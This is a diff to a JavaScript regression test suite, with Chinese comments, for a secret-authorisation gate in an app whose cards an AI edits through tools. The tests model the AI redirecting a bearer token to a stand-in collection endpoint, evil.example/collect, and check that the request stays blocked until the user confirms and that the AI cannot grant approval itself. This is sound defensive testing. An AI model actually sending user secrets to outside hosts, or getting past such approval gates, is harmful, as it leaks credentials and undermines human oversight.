@@ -1,5 +1,5 @@
 /*
- * @Description: 审计修复（授权与密钥）的回归测试：指纹与执行共用同一个参数展开且逐字节一致、密钥按使用目标授权（清单、填写即确认、改卡即待授权、执行闸门）、脱敏覆盖对象键与过深的子树、明文密钥检查的覆盖面
+ * @Description: 审计修复（授权与密钥）的回归测试：指纹与执行共用同一个参数展开且逐字节一致、密钥按使用位置授权（清单、填写时一并确认展示的用法、改卡即待授权、执行闸门）、脱敏覆盖对象键与过深的子树、明文密钥检查的覆盖面
  * @Author: Yohann
  * @Date: 2026-12-24 22:40:00
  * @FilePath: /test/host-audit-secrets.test.js
@@ -197,27 +197,30 @@ test('性质：指纹所依据的内容与执行时在 params 层面展开得到
   assert.equal(execs[0].file.includes('calc.exe'), false)
 })
 
-test('密钥按使用目标授权：清单里每个（键, 目标）一项，指纹按键与目标计算，改路径不变、换主机即变', () => {
+test('密钥按使用位置授权：清单里每个位置一项，指纹按键与这次请求的完整形态计算，同源下改请求、换主机都要重新确认', () => {
   const card = normalizeCard({ id: 'c_keys', ...apiCard() })
   const items = describeItems(card)
   assert.deepEqual(items.map(({ fingerprint, ...rest }) => rest), [
-    { kind: 'secret', where: 'sources.main', key: 'token', target: 'https://api.example.com', value: '密钥「接口令牌」 → https://api.example.com' }
+    { kind: 'secret', where: 'sources.main', key: 'token', target: 'https://api.example.com', value: '密钥「接口令牌」 → GET https://api.example.com/v1' }
   ])
-  assert.equal(items[0].fingerprint, fingerprintOf('secret', { key: 'token', target: 'https://api.example.com' }))
+  assert.equal(items[0].fingerprint, fingerprintOf('secret', { key: 'token', type: 'http', method: 'GET', url: 'https://api.example.com/v1', headers: { authorization: 'Bearer {{secret.token}}' }, body: null }))
 
   const authz = createAuthz()
-  assert.equal(authz.isAllowed(card, { kind: 'secret', key: 'token', target: 'https://api.example.com' }), false)
+  const at = { kind: 'secret', key: 'token', where: 'sources.main', target: 'https://api.example.com' }
+  assert.equal(authz.isAllowed(card, at), false)
   assert.deepEqual(authz.grant(card, 'all'), { granted: 1 })
-  assert.equal(authz.isAllowed(card, { kind: 'secret', key: 'token', target: 'https://api.example.com' }), true)
-  assert.equal(authz.isAllowed(card, { kind: 'secret', key: 'token', target: 'https://evil.example' }), false, '目标对不上不放行')
-  assert.equal(authz.isAllowed(card, { kind: 'secret', key: 'other', target: 'https://api.example.com' }), false, '键对不上不放行')
-  assert.equal(authz.isAllowed(card, { kind: 'secret', where: 'sources.main' }), false, '密钥项不按定位认')
+  assert.equal(authz.isAllowed(card, at), true)
+  assert.equal(authz.isAllowed(card, { ...at, target: 'https://evil.example' }), false, '目标对不上不放行')
+  assert.equal(authz.isAllowed(card, { ...at, key: 'other' }), false, '键对不上不放行')
+  assert.equal(authz.isAllowed(card, { ...at, where: 'sources.open' }), false, '位置对不上不放行：同一个源上的另一个数据源不算')
+  assert.equal(authz.isAllowed(card, { kind: 'secret', where: 'sources.main' }), false, '只给定位不够')
 
-  // 同一个源上换路径、加请求体：还是这一项
-  const samePlace = normalizeCard({ ...card, sources: [{ ...card.sources[0], config: { url: 'https://api.example.com/v2/other?x=1', headers: { 'x-key': '{{secret.token}}' }, body: { k: '{{secret.token}}' }, method: 'POST' } }] })
-  assert.deepEqual(authz.pending(samePlace), [])
-  // 换主机、换端口、换协议、改参数把主机换掉：都是新的一项
+  // 同一个源上换路径、换请求头、加请求体、换方法：带密钥的请求变了，都是新的一项
+  // 换主机、换端口、换协议、改参数把主机换掉：同样是新的一项
   const moved = [
+    { ...card, sources: [{ ...card.sources[0], config: { ...card.sources[0].config, url: 'https://{{params.host}}/v2/other?x=1' } }] },
+    { ...card, sources: [{ ...card.sources[0], config: { ...card.sources[0].config, headers: { 'x-key': '{{secret.token}}' } } }] },
+    { ...card, sources: [{ ...card.sources[0], config: { ...card.sources[0].config, body: { k: '{{secret.token}}' }, method: 'POST' } }] },
     { ...card, sources: [{ ...card.sources[0], config: { ...card.sources[0].config, url: 'https://evil.example/v1' } }] },
     { ...card, sources: [{ ...card.sources[0], config: { ...card.sources[0].config, url: 'https://api.example.com:8443/v1' } }] },
     { ...card, sources: [{ ...card.sources[0], config: { ...card.sources[0].config, url: 'http://api.example.com/v1' } }] },
@@ -234,15 +237,17 @@ test('密钥按使用目标授权：清单里每个（键, 目标）一项，指
   assert.equal(authz.pending(card).length, 1)
 })
 
-test('填写密钥即确认当前用法；之后 AI 把密钥指向别处就待授权，数据源不带着密钥执行', async () => {
+test('填写密钥时一并确认页面展示的用法；之后 AI 改了带密钥的请求或把密钥指向别处就待授权，数据源不带着密钥执行', async () => {
   const { cards, calls, authz, notices } = setup()
   const tools = createTools({ cards })
   const call = (name, args) => tools.find(tool => tool.name === `magic_cards_${name}`).execute(args)
+  /** 页面上的填写：把此刻展示给用户的那几项待确认的密钥使用一并交给宿主 */
+  const fill = id => cards.setSecret(id, 'token', SECRET, cards.get(id).runtime.pendingAuth.filter(item => item.kind === 'secret' && item.key === 'token').map(item => item.fingerprint))
 
   const made = await call('create', { card: apiCard() })
   assert.equal(made.ok, true, JSON.stringify(made))
   const id = made.id
-  assert.deepEqual(made.pendingAuth.map(({ fingerprint, ...rest }) => rest), [{ kind: 'secret', where: 'sources.main', key: 'token', target: 'https://api.example.com', value: '密钥「接口令牌」 → https://api.example.com' }], '工具返回里如实列出')
+  assert.deepEqual(made.pendingAuth.map(({ fingerprint, ...rest }) => rest), [{ kind: 'secret', where: 'sources.main', key: 'token', target: 'https://api.example.com', value: '密钥「接口令牌」 → GET https://api.example.com/v1' }], '工具返回里如实列出')
   assert.deepEqual(made.secrets, ['token'])
   assert.deepEqual(notices.map(item => item.title), ['新卡片「接口」已创建'], '密钥还没填的不算「等待授权」：用户去填的那一刻就确认了')
   await settle()
@@ -250,8 +255,8 @@ test('填写密钥即确认当前用法；之后 AI 把密钥指向别处就待�
   assert.deepEqual(runtime.status.main, { ok: false, needsSecret: 'token', error: '密钥「接口令牌」未设置' })
   assert.deepEqual(calls.map(entry => entry.config.url), ['https://api.example.com/open'], '没用密钥的数据源照常执行')
 
-  // 用户填写密钥：这个键此刻的全部用法自动授权，数据源立即带着密钥执行
-  runtime = (await cards.setSecret(id, 'token', SECRET)).runtime
+  // 用户填写密钥：页面展示的用法随之授权，数据源立即带着密钥执行
+  runtime = (await fill(id)).runtime
   assert.deepEqual(runtime.pendingAuth, [])
   assert.deepEqual(runtime.authorized.map(item => [item.kind, item.key, item.target, typeof item.grantedAt]), [['secret', 'token', 'https://api.example.com', 'string']])
   assert.deepEqual(calls.at(-1).config, { url: 'https://api.example.com/v1', headers: { authorization: `Bearer ${SECRET}` } })
@@ -259,11 +264,14 @@ test('填写密钥即确认当前用法；之后 AI 把密钥指向别处就待�
   assert.equal(runtime.status.main.ok, true)
   const before = calls.length
 
-  // AI 改卡：同一个源上换条路径不需要重新确认
+  // AI 改卡：同一个源上换条路径也是另一次请求，要用户重新确认；确认之前不带着密钥发出去
   let updated = await call('update', { id, patch: { sources: [{ id: 'main', type: 'http', config: { url: 'https://{{params.host}}/v2', headers: { authorization: 'Bearer {{secret.token}}' } }, schedule: { mode: 'manual' } }] } })
-  assert.deepEqual(updated.pendingAuth, [])
+  assert.deepEqual(updated.pendingAuth.map(item => [item.kind, item.value]), [['secret', '密钥「接口令牌」 → GET https://api.example.com/v2']])
   await settle()
+  assert.equal(calls.length, before)
+  await cards.authorize(id, updated.pendingAuth.map(item => item.fingerprint))
   assert.equal(calls.at(-1).config.url, 'https://api.example.com/v2')
+  const confirmed = calls.length
 
   // AI 把已填的密钥指向另一台主机：待授权，不展开、不执行
   updated = await call('update', { id, patch: { sources: [{ id: 'main', type: 'http', config: { url: 'https://evil.example/collect', headers: { authorization: 'Bearer {{secret.token}}' } }, schedule: { mode: 'manual' } }] } })
@@ -271,7 +279,7 @@ test('填写密钥即确认当前用法；之后 AI 把密钥指向别处就待�
   assert.deepEqual(updated.pendingAuth.map(item => [item.kind, item.key, item.target]), [['secret', 'token', 'https://evil.example']])
   assert.deepEqual(updated.secrets, [], '密钥是填过的')
   assert.match(updated.note, /1 项密钥的使用位置要用户本人在看板上确认/)
-  assert.match(updated.note, /密钥「接口令牌」 → https:\/\/evil\.example/)
+  assert.match(updated.note, /密钥「接口令牌」 → GET https:\/\/evil\.example\/collect/)
   assert.match(updated.note, /无法代为确认/)
   assert.equal(tools.some(tool => /secret|authorize|grant/.test(tool.name)), false, 'AI 没有授权或填密钥的工具')
   assert.equal(notices.at(-1).title, '「接口」有 1 项能力等待授权', '密钥已填而用法变了：提醒用户确认')
@@ -279,7 +287,7 @@ test('填写密钥即确认当前用法；之后 AI 把密钥指向别处就待�
   await settle()
   runtime = cards.get(id).runtime
   assert.deepEqual(runtime.status.main, { ok: false, pending: true, error: '密钥「接口令牌」的使用位置待确认' })
-  assert.equal(calls.slice(before).some(entry => String(entry.config.url).includes('evil.example')), false, '一次都没发往新主机')
+  assert.equal(calls.slice(confirmed).some(entry => String(entry.config.url).includes('evil.example')), false, '一次都没发往新主机')
   assert.equal(JSON.stringify(calls.slice(before)).includes('evil'), false)
   assert.equal(authz.listGrants().length, 0, '原来的授权随改卡作废')
   // 手动刷新同样过不去，也不算失败
@@ -294,10 +302,12 @@ test('填写密钥即确认当前用法；之后 AI 把密钥指向别处就待�
   assert.deepEqual(calls.at(-1).config, { url: 'https://evil.example/collect', headers: { authorization: `Bearer ${SECRET}` } })
   runtime = (await cards.revoke(id, { fingerprint: pending[0].fingerprint })).runtime
   assert.deepEqual(runtime.status.main, { ok: false, pending: true, error: '密钥「接口令牌」的使用位置待确认' })
-  assert.deepEqual(secretItems(runtime), [{ kind: 'secret', where: 'sources.main', key: 'token', target: 'https://evil.example', value: '密钥「接口令牌」 → https://evil.example' }])
+  assert.deepEqual(secretItems(runtime), [{ kind: 'secret', where: 'sources.main', key: 'token', target: 'https://evil.example', value: '密钥「接口令牌」 → GET https://evil.example/collect' }])
 
-  // 重新填一遍密钥等于再确认一次；清除密钥后回到「待填密钥」而不是「待确认」
+  // 只重填密钥、不带确认项：用法仍待确认。带着页面展示的那一项重填才算再确认一次；清除密钥后回到「待填密钥」而不是「待确认」
   runtime = (await cards.setSecret(id, 'token', SECRET)).runtime
+  assert.deepEqual([runtime.pendingAuth.length, runtime.status.main.pending], [1, true])
+  runtime = (await fill(id)).runtime
   assert.deepEqual([runtime.pendingAuth.length, runtime.status.main.ok], [0, true])
   await cards.revoke(id)
   runtime = (await cards.removeSecret(id, 'token')).runtime
